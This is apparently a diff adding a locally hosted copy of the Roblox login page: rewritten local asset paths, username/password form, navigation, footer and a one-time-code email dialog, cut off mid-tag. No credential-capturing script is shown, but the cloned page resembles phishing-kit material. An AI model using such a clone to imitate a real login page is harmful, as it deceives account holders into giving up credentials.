+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="AccountSelector" data-bundle-source="Main" href="assets/css/65a98f51e494ef823bbcdccfd97ba50d15193236fe88f1edccb9ab3383c51b37-AccountSelector.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="Captcha" data-bundle-source="Main" href="assets/css/bc960ab1460ffb77f7d3e4cfd68381d1ee9ed8e96a02991524ee01d72532d365-Captcha.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="AccountRecoveryModal" data-bundle-source="Main" href="assets/css/4b5dce375cef78073d2192583d1ecd458f10c308fa99847d649d5ec801bebd61.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="ReactLogin" data-bundle-source="Main" href="assets/css/bb407708078bb8cf3aa6e6351582258f9281d0038dbe72c214ebf1fd9c7e1d4e-ReactLogin.css">
+
+    
+
+    <link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="ItemPurchaseUpsell" data-bundle-source="Main" href="assets/css/e6a5bb1d3ca43a00fa97058f00fe64b3f335fd9367fa02f50be79e619d85a4a8-ItemPurchaseUpsell.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="ItemPurchase" data-bundle-source="Main" href="assets/css/44ccc643b6d65e35d6aa6342e9aa844d00d27e33a47fd04be37fe5a7c72b7991-ItemPurchase.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="IdVerification" data-bundle-source="Main" href="assets/css/a37c48abc410f2ee5ab8d7ff1770ce6071c2c881949db15a0242fac9436640be-IdVerification.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="AccessManagementUpsell" data-bundle-source="Main" href="assets/css/d45e200658a1343116bbf4a88c367d093758085e7d001918d641c85b2143468f-AccessManagementUpsell.css">
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="GameLaunch" data-bundle-source="Main" href="assets/css/df0afae295805771ee92ad08735f1f643ced6e97823478c6a213d6a105bd78b9-GameLaunch.css">
+
+
+    
+
+
+
+
+<link rel="stylesheet" onerror="Roblox.BundleDetector &amp;&amp; Roblox.BundleDetector.reportBundleError(this)" data-bundlename="UserAgreementsChecker" data-bundle-source="Main" href="assets/css/f401268ebc090113a61a0cd2b4ceb4d248a780da241aec24bdce0e0a3f5c7e0a-UserAgreementsChecker.css">
+
+
+
+    
+
+
+
+
+
+
+    
+
+    
+
+
+    
+
+
+    
+
+
+    
+
+
+
+
+
+    
+
+    
+        
+
+
+
+
+    
+
+
+<meta name="thumbnail-meta-data" data-is-webapp-cache-enabled="False" data-webapp-cache-expirations-timespan="00:01:00" data-request-min-cooldown="1000" data-request-max-cooldown="30000" data-request-max-retry-attempts="4" data-request-batch-size="100" data-thumbnail-metrics-sample-size="20" data-concurrent-thumbnail-request-count="4">
+                          
+
+<style type="text/css">.bg-common-backdrop{background-color:var(--color-common-backdrop)}.shadow-transient-high{box-shadow:var(--size-0) var(--size-50) var(--size-100) -.5px var(--alpha-color-shadow-subtle),var(--size-0) var(--size-250) var(--size-500) -.75px var(--alpha-color-shadow-subtle),var(--size-0) var(--size-400) var(--size-800) -1px var(--alpha-color-shadow-subtle),var(--size-0) var(--size-1200) var(--size-1400) -1.5px var(--alpha-color-shadow-subtle)}.shadow-transient-low{box-shadow:var(--size-0) var(--size-50) var(--size-100) -.5px var(--alpha-color-shadow-subtle),var(--size-0) var(--size-250) var(--size-500) -.75px var(--alpha-color-shadow-subtle)}.foundation-web-portal-zindex{z-index:1050}.fui-future-shadow-affixed-low{box-shadow:0 0 var(--size-100) 0 var(--fui-future-alpha-color-shadow-subtle),0 0 var(--size-500) 0 var(--fui-future-alpha-color-shadow-subtle)}.light-theme,.system-theme,:root{--alpha-color-shadow-subtle:rgba(0,0,0,.08);--fui-future-alpha-color-shadow-subtle:rgba(0,0,0,.08);--fui-future-alpha-color-system-progress:var(--light-mode-system-contrast)}.dark-theme{--alpha-color-shadow-subtle:rgba(4,4,8,.25);--fui-future-alpha-color-shadow-subtle:rgba(4,4,8,.25);--fui-future-alpha-color-system-progress:var(--dark-mode-system-contrast)}@media (prefers-color-scheme:dark){:is(:root,.system-theme){--alpha-color-shadow-subtle:rgba(4,4,8,.25);--fui-future-alpha-color-shadow-subtle:rgba(4,4,8,.25);--fui-future-alpha-color-system-progress:var(--dark-mode-system-contrast)}}:is(:root,.light-theme,.system-theme) .stroke-contrast-alpha{border-color:rgba(27,37,75,.5)}.dark-theme .stroke-contrast-alpha{border-color:rgba(208,217,251,.4)}@media (prefers-color-scheme:dark){:is(:root,.system-theme) .stroke-contrast-alpha{border-color:rgba(208,217,251,.4)}}.foundation-web-input.stroke-contrast-alpha:focus,.foundation-web-input.stroke-contrast-alpha:focus-within,.foundation-web-input.stroke-emphasis:focus,.foundation-web-input.stroke-emphasis:focus-within{border-color:var(--color-system-emphasis);box-shadow:inset 0 0 0 1px var(--color-system-emphasis)}.foundation-web-input.stroke-system-alert:focus,.foundation-web-input.stroke-system-alert:focus-within{box-shadow:inset 0 0 0 1px var(--color-system-alert)}</style><style type="text/css">.foundation-web-dialog-overlay{bottom:0;display:grid;left:0;overflow-y:auto;place-items:center;position:fixed;right:0;top:0}.foundation-web-dialog-close-container{right:var(--size-300);top:var(--size-300);z-index:1}.foundation-web-dialog-hero-media{border-top-left-radius:var(--radius-large);border-top-right-radius:var(--radius-large);margin-left:calc(var(--stroke-standard)*-1);margin-right:calc(var(--stroke-standard)*-1);margin-top:calc(var(--stroke-standard)*-1);overflow:clip}.foundation-web-dialog-content[data-size=Small]{max-width:calc(var(--size-100)*80);min-width:calc(var(--size-100)*75)}.foundation-web-dialog-content[data-size=Medium]{max-width:calc(var(--size-100)*120);min-width:calc(var(--size-100)*75)}.foundation-web-dialog-content[data-size=Large]{max-width:calc(var(--size-100)*160);min-width:calc(var(--size-100)*75)}@keyframes foundation-web-dialog-backdrop-fade-in{0%{opacity:0}to{opacity:1}}@keyframes foundation-web-dialog-backdrop-fade-out{0%{opacity:1}to{opacity:0}}@keyframes foundation-web-dialog-content-scale-in{0%{transform:scale(.975)}to{transform:scale(1)}}@keyframes foundation-web-dialog-content-scale-out{0%{transform:scale(1)}to{transform:scale(.975)}}@media (prefers-reduced-motion:no-preference){.foundation-web-dialog-overlay[data-state=open]{animation:foundation-web-dialog-backdrop-fade-in var(--time-100) var(--ease-linear)}.foundation-web-dialog-overlay[data-state=closed]{animation:foundation-web-dialog-backdrop-fade-out var(--time-100) var(--ease-linear)}.foundation-web-dialog-content[data-state=open]{animation:foundation-web-dialog-content-scale-in var(--time-300) var(--ease-standard-out)}.foundation-web-dialog-content[data-state=closed]{animation:foundation-web-dialog-content-scale-out var(--time-300) var(--ease-standard-out)}}</style><link rel="stylesheet" href="styles.css?v=2"></head>
+<body id="rbx-body" dir="ltr" class="rbx-body dark-theme forced-theme builder-font color-mode-dark" data-performance-relative-value="0.005" data-internal-page-name="Login" data-send-event-percentage="0" style="pointer-events: unset;">
+    <div id="theme-background" class="hidden"></div>
+
+
+    
+    <meta name="csrf-token" data-token="hT0R74tBBwHX">
+
+    
+    
+
+    
+
+
+<div id="image-retry-data" data-image-retry-max-times="30" data-image-retry-timer="500" data-ga-logging-percent="10">
+</div><div id="http-retry-data" data-http-retry-max-timeout="0" data-http-retry-base-timeout="0" data-http-retry-max-times="1">
+</div>    
+
+
+<div id="wrap" class="wrap no-gutter-ads logged-out">
+
+
+<div id="navigation-container" class="builder-font" data-number-of-autocomplete-suggestions="7">
+    <div id="header" class="navbar-fixed-top rbx-header" role="navigation"> <div class="container-fluid"> <div class="rbx-navbar-header"> <div id="header-menu-icon" class="rbx-nav-collapse"><button type="button" id="skip-to-main-content" class="foundation-web-button relative clip group/interactable focus-visible:outline-focus disabled:outline-none cursor-pointer relative flex items-center justify-center stroke-none padding-y-none select-none radius-small text-label-small height-600 padding-x-small bg-action-emphasis content-action-emphasis" style="text-decoration: none;"><div aria-hidden="true" data-testid="foundation-web-state-layer" class="absolute inset-[0] transition-colors group-hover/interactable:bg-[var(--color-state-hover)] group-active/interactable:bg-[var(--color-state-press)] group-disabled/interactable:bg-none"></div><span class="flex items-center min-width-0 gap-xsmall"><span class="padding-y-xsmall text-truncate-end text-no-wrap">Skip to Main Content</span></span></button></div> <div class="navbar-header"> <a id="nav-logo-link" class="navbar-brand" href="https://www.roblox.com/"> <span class="icon-logo"></span><span class="icon-logo-r"></span> </a> <div id="age-badge-container"></div> </div> </div> <ul class="nav rbx-navbar hidden-xs hidden-sm col-md-5 col-lg-4"> <li> <a id="nav-charts-md-link" class="font-header-2 nav-menu-title text-header" href="/charts">Charts</a> </li> <li> <a id="nav-marketplace-md-link" class="font-header-2 nav-menu-title text-header" href="/catalog">Marketplace</a> </li> <li> <a id="header-develop-md-link" class="font-header-2 nav-menu-title text-header" href="https://create.roblox.com/">Create</a> </li> <li id="navigation-robux-container"><div><a href="https://www.roblox.com/upgrades/robux?ctx=navpopover" class="foundation-web-link inline-flex items-center gap-xsmall content-emphasis no-underline motion-safe:transition-opacity hover:cursor-pointer hover:[opacity:0.8] radius-xsmall focus-visible:[outline-style:solid] focus-visible:[outline-width:var(--stroke-standard)] focus-visible:[outline-color:var(--color-system-emphasis)] font-header-2 nav-menu-title text-header robux-menu-btn">Robux</a></div></li> </ul> <ul class="nav rbx-navbar hidden-md hidden-lg col-xs-12"> <li> <a id="nav-charts-sm-link" class="font-header-2 nav-menu-title text-header" href="/charts">Charts</a> </li> <li> <a id="nav-marketplace-sm-link" class="font-header-2 nav-menu-title text-header" href="/catalog">Marketplace</a> </li> <li> <a id="header-develop-sm-link" class="font-header-2 nav-menu-title text-header" href="https://create.roblox.com/">Create</a> </li> <li id="navigation-robux-mobile-container"><div><a href="https://www.roblox.com/upgrades/robux?ctx=navpopover" class="foundation-web-link inline-flex items-center gap-xsmall content-emphasis no-underline motion-safe:transition-opacity hover:cursor-pointer hover:[opacity:0.8] radius-xsmall focus-visible:[outline-style:solid] focus-visible:[outline-width:var(--stroke-standard)] focus-visible:[outline-color:var(--color-system-emphasis)] font-header-2 nav-menu-title text-header robux-menu-btn">Robux</a></div></li> </ul> <div id="right-navigation-header"><div data-testid="navigation-search-input" class="navbar-left navbar-search col-xs-5 col-sm-6 col-md-2 col-lg-3 shown" role="search"><div class="input-group"><form name="search-form" action="/search"><div class="form-has-feedback"><input id="navbar-search-input" type="search" name="search-bar" data-testid="navigation-search-input-field" class="form-control input-field new-input-field" placeholder="Search" maxlength="120" autocomplete="off" autocorrect="off" autocapitalize="off" spellcheck="false" value=""></div></form><div class="input-group-btn"><button data-testid="navigation-search-input-search-button" class="input-addon-btn" type="submit" aria-label="Search"><span aria-hidden="true" data-testid="foundation-web-icon" class="grow-0 shrink-0 basis-auto icon icon-regular-magnifying-glass size-[var(--icon-size-medium)] [vertical-align:middle] margin-x-[6px] opacity-[0.7]"></span></button></div></div><ul class="dropdown-menu new-dropdown-menu" role="menu"><li class="navbar-search-option rbx-clickable-li new-selected"><a href="https://www.roblox.com/discover/?keyword=" class="foundation-web-link inline-flex items-center gap-xsmall content-emphasis no-underline motion-safe:transition-opacity hover:cursor-pointer hover:[opacity:0.8] radius-xsmall focus-visible:[outline-style:solid] focus-visible:[outline-width:var(--stroke-standard)] focus-visible:[outline-color:var(--color-system-emphasis)] new-navbar-search-anchor"><span aria-hidden="true" data-testid="foundation-web-icon" class="grow-0 shrink-0 basis-auto icon icon-regular-circle-play size-[var(--icon-size-medium)] [vertical-align:middle] navbar-list-option-icon"></span><span class="navbar-list-option-text"></span><span class="navbar-list-option-suffix">in Games</span></a></li><li class="navbar-search-option rbx-clickable-li"><a href="https://www.roblox.com/catalog?CatalogContext=1&amp;keyword=" class="foundation-web-link inline-flex items-center gap-xsmall content-emphasis no-underline motion-safe:transition-opacity hover:cursor-pointer hover:[opacity:0.8] radius-xsmall focus-visible:[outline-style:solid] focus-visible:[outline-width:var(--stroke-standard)] focus-visible:[outline-color:var(--color-system-emphasis)] new-navbar-search-anchor"><span aria-hidden="true" data-testid="foundation-web-icon" class="grow-0 shrink-0 basis-auto icon icon-regular-shopping-basket size-[var(--icon-size-medium)] [vertical-align:middle] navbar-list-option-icon"></span><span class="navbar-list-option-text"></span><span class="navbar-list-option-suffix">in Marketplace</span></a></li><li class="navbar-search-option rbx-clickable-li"><a href="https://www.roblox.com/search/communities?keyword=" class="foundation-web-link inline-flex items-center gap-xsmall content-emphasis no-underline motion-safe:transition-opacity hover:cursor-pointer hover:[opacity:0.8] radius-xsmall focus-visible:[outline-style:solid] focus-visible:[outline-width:var(--stroke-standard)] focus-visible:[outline-color:var(--color-system-emphasis)] new-navbar-search-anchor"><span aria-hidden="true" data-testid="foundation-web-icon" class="grow-0 shrink-0 basis-auto icon icon-regular-three-people size-[var(--icon-size-medium)] [vertical-align:middle] navbar-list-option-icon"></span><span class="navbar-list-option-text"></span><span class="navbar-list-option-suffix">in Communities</span></a></li><li class="navbar-search-option rbx-clickable-li"><a href="https://create.roblox.com/store/models?keyword=" class="foundation-web-link inline-flex items-center gap-xsmall content-emphasis no-underline motion-safe:transition-opacity hover:cursor-pointer hover:[opacity:0.8] radius-xsmall focus-visible:[outline-style:solid] focus-visible:[outline-width:var(--stroke-standard)] focus-visible:[outline-color:var(--color-system-emphasis)] new-navbar-search-anchor"><span aria-hidden="true" data-testid="foundation-web-icon" class="grow-0 shrink-0 basis-auto icon icon-regular-building-store size-[var(--icon-size-medium)] [vertical-align:middle] navbar-list-option-icon"></span><span class="navbar-list-option-text"></span><span class="navbar-list-option-suffix">in Creator Store</span></a></li></ul><div id="search-landing-root" data-testid="search-landing-root" class="search-landing-root"></div></div><div class="search-overlay"></div><div class="navbar-right rbx-navbar-right"><ul class="nav navbar-right rbx-navbar-right-nav"><li class="signup-button-container"><a href="https://www.roblox.com/account/signupredir?returnUrl=" id="sign-up-button" class="foundation-web-link inline-flex items-center gap-xsmall content-emphasis no-underline motion-safe:transition-opacity hover:cursor-pointer hover:[opacity:0.8] radius-xsmall focus-visible:[outline-style:solid] focus-visible:[outline-width:var(--stroke-standard)] focus-visible:[outline-color:var(--color-system-emphasis)] rbx-navbar-signup btn-growth-sm nav-menu-title signup-button">Sign Up</a></li><li class="login-action"></li><li class="rbx-navbar-right-search"><button type="button" class="rbx-menu-item btn-navigation-nav-search-white-md" aria-label="Search"><span aria-hidden="true" data-testid="foundation-web-icon" class="grow-0 shrink-0 basis-auto icon icon-regular-magnifying-glass size-[var(--icon-size-xlarge)] [vertical-align:middle]"></span></button></li></ul></div></div> </div> </div> <div id="left-navigation-container"></div> <div id="verificationUpsell-container"><div></div></div> <div id="phoneVerificationUpsell-container"> <div phoneverificationupsell-container=""></div> </div> <div id="contactMethodPrompt-container"> <div contactmethodprompt-container=""></div> </div> <div id="navigation-account-switcher-container"> <div navigation-account-switcher-container=""></div> </div> 
+
+</div>
+    <main class="container-main content-no-ads 
+                
+                
+                
+                
+                " id="container-main" tabindex="-1">
+            
+            <div class="alert-container">
+                <noscript>
+                    <div>
+                        <div class="alert-info" role="alert">Please enable Javascript to use all the features on this site.
+                        </div>
+                    </div>
+                </noscript>
+
+                
+
+
+            </div>
+
+        <div id="prompts-orchestrator"></div>
+
+        <div class="content" id="content">
+            
+<div id="react-login-web-app" class="login-container"><div id="background-image" class="background-image marketing-background-2"><div class="login-content-wrapper"><div id="login-base" class="login-base-container" data-force-passwordless-login-ready="true" data-force-passwordless-login-email-otp-enabled="true" data-force-passwordless-login-passkey-enabled="true"><div class="section-content login-section" data-testid="login-password-form"><h1 class="login-header">Login to Roblox</h1><div id="login-form"><div><div class="login-form-container"><form class="login-form" name="loginForm"><div class="form-group username-form-group"><label for="login-username" class="sr-only">Username/Email/Phone</label><input id="login-username" name="username" type="text" class="form-control input-field" autocomplete="username webauthn" placeholder="Username/Email/Phone" value=""></div><div class="form-group password-form-group"><label for="login-password" class="sr-only">Password</label><input id="login-password" name="password" type="password" class="form-control input-field" placeholder="Password" value=""><div aria-live="polite"></div></div><button type="button" id="login-button" class="btn-full-width login-button btn-secondary-md">Log In</button></form></div></div></div><div class="text-center forgot-credentials-link"><a id="forgot-credentials-link" class="text-link" href="https://www.roblox.com/login/forgot-password-or-username" target="_self">Forgot Password or Username?</a></div><div><div class="alternative-login-divider-container"><div class="rbx-divider alternative-login-divider"></div></div><button type="button" id="otp-login-button" class="btn-full-width btn-control-md otp-login-button">Email Me a One-Time Code</button><button type="button" id="cross-device-login-button" class="btn-full-width btn-control-md cross-device-login-button"><span>Quick Sign-in</span></button></div><button type="button" id="other-sign-in-options-button" class="btn-full-width btn-control-md other-sign-in-options-button">Other sign-in options</button><div id="crossDeviceLoginDisplayCodeModal-container"></div><div id="otp-login-container"></div><div id="account-switcher-confirmation-modal-container"></div><div class="text-center"><div class="signup-option"><span class="no-account-text">Don't have an account?</span><a id="sign-up-link" class="text-link signup-link" href="https://www.roblox.com/CreateAccount" target="_self">Sign Up</a></div></div></div><div id="react-login-account-limit-error-container"></div></div><div><div></div></div></div></div></div>
+
+        </div>
+    </main><!--Bootstrap Footer React Component -->
+
+<footer class="container-footer" id="footer-container" data-is-giftcards-footer-enabled="True"><div class="footer"><ul class="row footer-links flex flex-wrap justify-center padding-bottom-xxsmall"><li class="footer-link"><a href="https://www.roblox.com/info/about-us?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">About Us</a></li><li class="footer-link"><a href="https://www.roblox.com/info/jobs?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">Jobs</a></li><li class="footer-link"><a href="https://www.roblox.com/info/blog?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">Newsroom</a></li><li class="footer-link"><a href="https://www.roblox.com/info/parents?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">Parents</a></li><li class="footer-link"><a href="https://www.roblox.com/giftcards?locale=en_us" class="text-footer-nav giftcards" target="_blank" rel="noreferrer">Buy Gift Cards</a></li><li class="footer-link"><a href="https://www.roblox.com/info/help?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">Help</a></li><li class="footer-link"><a href="https://www.roblox.com/info/terms?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">Terms</a></li><li class="footer-link"><a href="https://www.roblox.com/info/accessibility?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">Accessibility</a></li><li class="footer-link"><a href="https://www.roblox.com/info/privacy?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">Privacy</a></li><li class="footer-link"><button class="text-footer-nav footer-button-link" type="button">Your Privacy Choices<img src="data:image/webp;base64,UklGRrADAABXRUJQVlA4WAoAAAAQAAAAOwAAHAAAQUxQSOsAAAABgGNt2zHnHdaetLadLtmNsQDbdlLbtsqkHpSxbX/zj/U9G4iICSCX4uiiGdPdq8/vTNOFUWLyNGXwlFk4ZSf9ye6pKm4tXN+UK90IXLBwPxfgImDPArjr70Q5b4GcUTiUWjCFYiJKvAaxXMaTqMcC2yUKP8I5DM39x/nPmrAAjxqQ9LdIdy9Ir3dI9yYk4zTSZBHDYfnRpzgnkZIhnAExpd+j3KYSiepQqkVEpF3HWNWQY/gBwn4YOY/Y5m8znFz7tT7z9dTsR+5KMkdvBF6Em+EMMXkoTyvfPv/6Z+6aBc/N/1/n22WpcnIJAFZQOCCeAgAAsA4AnQEqPAAdAD6ROJhIJaMiITAb+ACwEglsAJ0yhHXno/mCVb+y7BwXfr7x7eqjbAeYD9bPVz9BvlAdYb6AHlp/uB8G3+A/4Pphu/TXQhi//S809EB69BEZldQNIV/eNVlDmUDW33lPn0iGBlkHEoP7xzvxv4W7IPVKwg+gAO9wOYzsI8BSlu/ljXZqxJsDV2tD+qayuJoxUFkUptaQf93n7fV4hUgJ+Uf/kpj4AqJAtsX5hJKtHHJlA0l7tylf+1SOJ1un0rrDm2Up4a6mCFRb/+W/vzfxAH3D9myHP/NfjX7ifoc/H7vgudmvtLqz+hb9lyHGakbAh+at5OqNY8Lo7/c/Rd1YFFWBSYBdcwPiQzjecF1Xv8R2dj9vKtM9tG+6SEBuPEV31LvRnBpXZ2XjpXFA9v38V7MMCzD2xxa06JeC+cVPiHvpVzfH8c63KCGOBFLltx9UIWiwO/c0fNzieqYIEsY2OIkx/wrhbV4GMtEp1U/7N3a7/Qq9r/h+LEI8sYOrGm1MU2P/BL4fYeBDZFMdJZ519a6U9S4K0wTMro82cnTukNfm7VyZ5hONbhEmAOc3OOYiFKgqzFC716CnyAatzIyDr0CosyN1Uh1epW+K2w7UmZ36T6i2+3vzCUz+pCLHl5zfc3yHC5sTR9yT368/W2zLQGXLxDmulSMj6HAO2VABHUwOJFjwIZT/+SB3RcruT4FqGiItnt6evy0vY4eSL9ALvRwkehZMB6Xj/2dzV507O+xEyOf7DL0zpSV3B/Oxz2jju+fUOFvOLM2J+VLuONA8wTfqy78vrhQfIVlpkdzQ+ZzJ3vL/FVZIgcqzYBBbKgUTEjq/+jSvW3vcOy7IA539GoeB3ydM4gyDy0h9FTsf9CO0fQAAAA==" alt="" class="footer-postfixIcon"></button></li><li class="footer-link"><a href="https://www.roblox.com/sitemap?locale=en_us" class="text-footer-nav" target="_blank" rel="noreferrer">Sitemap</a></li><li></li></ul><div class="row copyright-container flex items-center justify-between padding-top-xlarge gutter-x-small"><div class="col-sm-6 col-md-3"><div class="language-selector-wrapper"><div class="flex flex-col gap-small form-group"><button type="button" role="combobox" aria-controls="radix-3" aria-expanded="false" aria-autocomplete="none" dir="ltr" data-state="closed" class="relative clip group/interactable outline-none foundation-web-input flex items-center justify-between width-full cursor-pointer bg-none stroke-standard radius-medium height-1000 padding-x-medium text-body-medium stroke-contrast-alpha focus-within:stroke-system-emphasis content-default"><div aria-hidden="true" data-testid="foundation-web-state-layer" class="absolute inset-[0] transition-colors group-hover/interactable:bg-[var(--color-state-hover)] group-active/interactable:bg-[var(--color-state-press)] group-disabled/interactable:bg-none"></div><div class="grow-1 text-truncate-split text-align-x-left"><span style="pointer-events: none;"><span class="foundation-web-menu-item-title text-no-wrap text-truncate-split content-emphasis">English (United States)</span></span></div><span aria-hidden="true" class="size-500 icon icon-regular-chevron-large-down content-default">▼</span></button></div></div></div><div class="col-sm-6 col-md-9"><p class="text-footer footer-note">©2026 Roblox Corporation. Roblox, the Roblox logo and Powering Imagination are among our registered and unregistered trademarks in the U.S. and other countries.</p></div></div></div></footer></div>
+    <div id="user-agreements-checker-container"></div>
+    <div id="access-management-upsell-container"><div id="legally-sensitive-content-component"></div></div>
+    <div id="global-privacy-control-checker-container"></div>
+    <div id="cookie-banner-wrapper" class="cookie-banner-wrapper"><div></div></div>
+
+<div id="PlaceLauncherStatusPanel" style="display:none" data-is-duar-auto-opt-in-enabled="true" data-is-duar-opt-out-disabled="true" data-os-name="Windows" data-protocol-roblox-locale="en_us" data-protocol-game-locale="en_us" data-protocol-channel-name="LIVE" data-protocol-studio-channel-name="LIVE" data-protocol-player-channel-name="LIVE" data-is-omit-player-channel-for-win-and-mac-enabled="true" data-is-www-common-game-launcher-enabled="true">
+</div>
+<iframe id="downloadInstallerIFrame" name="downloadInstallerIFrame" style="visibility:hidden;height:0;width:1px;position:absolute"></iframe>
+
+
+
+
+<div id="modal-confirmation" class="modal-confirmation" data-modal-type="confirmation">
+    <div id="modal-dialog" class="modal-dialog" role="dialog">
+        <div class="modal-content">
+            <div class="modal-header">
+                <button type="button" class="close" data-dismiss="modal">
+                    <span aria-hidden="true"><span class="icon-close"></span></span><span class="sr-only">Close</span>
+                </button>
+                <h5 class="modal-title"></h5>
+            </div>
+
+            <div class="modal-body">
+                <div class="modal-top-body">
+                    <div class="modal-message"></div>
+                    <div class="modal-image-container roblox-item-image" data-image-size="medium" data-no-overlays="" data-no-click="">
+                        <img class="modal-thumb" alt="generic image">
+                    </div>
+                    <div class="modal-checkbox checkbox">
+                        <input id="modal-checkbox-input" type="checkbox">
+                        <label for="modal-checkbox-input"></label>
+                    </div>
+                </div>
+                <div class="modal-btns">
+                    <a href="" id="confirm-btn"><span></span></a>
+                    <a href="" id="decline-btn"><span></span></a>
+                </div>
+                <div class="loading modal-processing">
+                    <img class="loading-default" src="https://images.rbxcdn.com/4bed93c91f909002b1f17f05c0ce13d1.gif" alt="Processing...">
+                </div>
+            </div>
+            <div class="modal-footer text-footer">
+
+            </div>
+        </div>
+    </div>
+</div>
+
+
+
+
+    
+
+
+
+    
+
+
+    
+
+    
+
+
+    
+
+
+    
+
+
+
+
+    
+
+    
+
+    
+
+    
+
+
+
+
+<meta name="sentry-meta" data-env-name="production" data-dsn="https://24df60727c94bd0aa14ab1269d104a21@o293668.ingest.us.sentry.io/4509158985826304" data-sample-rate="0.0005" data-traces-sample-rate="0.008">
+
+    
+
+    
+
+    
+
+    
+
+
+
+
+
+
+
+<div id="presence-registration-bootstrap-data" data-is-enabled="False" data-interval="15000"></div>
+
+
+
+    <div ng-modules="baseTemplateApp" class="ng-scope">
+        <!-- Template bundle: base -->
+
+
+    </div>
+
+    <div ng-modules="pageTemplateApp" class="ng-scope">
+        <!-- Template bundle: page -->
+
+
+    </div>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+    
+
+        
+
+
+
+
+    
+
+
+    
+
+    
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+    
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+    
+
+
+
+<iframe name="q7k2m8010129" aria-hidden="true" tabindex="-1" style="display: none;"></iframe><iframe id="px-ri-1794828299011" style="position:absolute;visibility:hidden;pointer-events:none;border:0;top:0;left:0;width:100px;height:100px;overflow:hidden;" aria-hidden="true" tabindex="-1" role="presentation" title="" sandbox="allow-scripts" srcdoc="&lt;!doctype html&gt;&lt;html&gt;&lt;head&gt;&lt;/head&gt;&lt;body&gt;&lt;script&gt;window.RI_PARAMS={&quot;f&quot;:&quot;p0d&quot;,&quot;v&quot;:&quot;5b31dec4-e1b0-11f1-867c-5b64c363da95&quot;,&quot;a&quot;:&quot;PXbf8PROpW&quot;,&quot;ts&quot;:1794828298589,&quot;commVersion&quot;:1}&lt;/script&gt;&lt;script src=&quot;https://ri.px-cloud.net/index.js?v=5b31dec4-e1b0-11f1-867c-5b64c363da95&amp;a=PXbf8PROpW&quot;&gt;&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;"></iframe><div><span style="position: absolute; left: -9999px; font-size: 72px; font-style: normal; font-weight: normal; letter-spacing: normal; line-break: auto; line-height: normal; text-transform: none; text-align: left; text-decoration: none; text-shadow: none; white-space: normal; word-break: normal; word-spacing: normal; font-family: test-font;">mmmmmmmmmmlli</span><span style="position: absolute; left: -9999px; font-size: 72px; font-style: normal; font-weight: normal; letter-spacing: normal; line-break: auto; line-height: normal; text-transform: none; text-align: left; text-decoration: none; text-shadow: none; white-space: normal; word-break: normal; word-spacing: normal; font-family: &quot;Goudy Stout&quot;;">mmmmmmmmmmlli</span></div>
+<div class="foundation-web-dialog-overlay foundation-web-portal-zindex bg-common-backdrop" id="otp-overlay" data-state="closed"><div role="dialog" id="otp-dialog" aria-labelledby="otp-dialog-title" data-state="open" class="relative radius-large bg-surface-100 stroke-muted stroke-standard foundation-web-dialog-content shadow-transient-high email-verify-code-dialog" data-size="Large" tabindex="-1" style="pointer-events: auto;"><div class="email-verify-code-header grid [grid-template-columns:minmax(var(--size-600),1fr)_minmax(0,auto)_minmax(var(--size-600),1fr)] items-center gap-small padding-x-large padding-y-small"><button type="button" class="email-verify-code-close justify-self-start flex bg-none stroke-none padding-none" aria-label="Close"><span aria-hidden="true" data-testid="foundation-web-icon" class="grow-0 shrink-0 basis-auto icon icon-regular-x size-[var(--icon-size-large)]"></span></button><h2 id="otp-dialog-title" class="text-title-large medium:text-heading-small text-align-x-center">Get One-Time Code</h2><div></div></div><div role="separator" data-orientation="horizontal" aria-orientation="horizontal" class="stroke-default self-stretch" style="border-right-width: 0px; border-bottom-width: 0px; box-sizing: border-box; border-style: solid; height: 0px; border-top-width: var(--stroke-standard); border-left-width: 0px;"></div><div class="padding-x-xlarge padding-bottom-xlarge email-verify-code-body padding-top-medium" id="otp-stage-email"><p class="email-verify-code-help-text text-body-small medium:text-body-large">Enter the email verified on your account to receive a one-time code.</p><div data-testid="text-input-wrapper" class="flex width-full flex-col gap-small undefined"><div data-testid="text-input-container" class="foundation-web-input flex items-center width-full stroke-standard bg-none height-1000 radius-medium padding-x-medium gap-x-small stroke-contrast-alpha focus-within:stroke-system-emphasis"><input type="email" id="otp-email-input" class="width-full padding-none bg-none stroke-none outline-none content-emphasis placeholder:content-muted text-body-medium placeholder:text-body-medium" aria-invalid="false" aria-label="Email" placeholder="Email" autocomplete="email" maxlength="320" value="" style="appearance: none;"></div></div><div class="email-verify-code-error-text text-body-small content-system-alert" id="otp-email-error"></div><button type="button" id="otp-send-code" disabled="" class="foundation-web-button opacity-[0.5] relative flex items-center justify-center stroke-none padding-y-none select-none radius-medium text-label-small height-800 